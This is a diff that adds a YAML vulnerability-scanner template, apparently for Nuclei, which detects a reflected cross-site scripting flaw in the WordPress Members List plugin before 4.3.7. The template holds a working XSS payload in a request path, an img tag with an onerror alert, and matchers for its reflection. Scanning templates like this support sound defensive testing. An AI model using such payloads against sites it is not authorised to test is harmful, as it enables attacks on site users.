@@ -1,0 +1,34 @@
+id: members-list-xss
+info:
+  name: WordPress Members List <4.3.7 - Cross-Site Scripting
+  severity: medium
+  tags:
+  - wp
+  - wordpress
+  - wp-plugin
+  - xss
+  - wpscan
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/wp-content/plugins/members-list/admin/view/user.php?page=%22%3E%3Cimg%20src%20onerror=alert(document.domain)%20x'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"><img src onerror=alert(document.domain) x'
+    - wrap tern-wrap
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
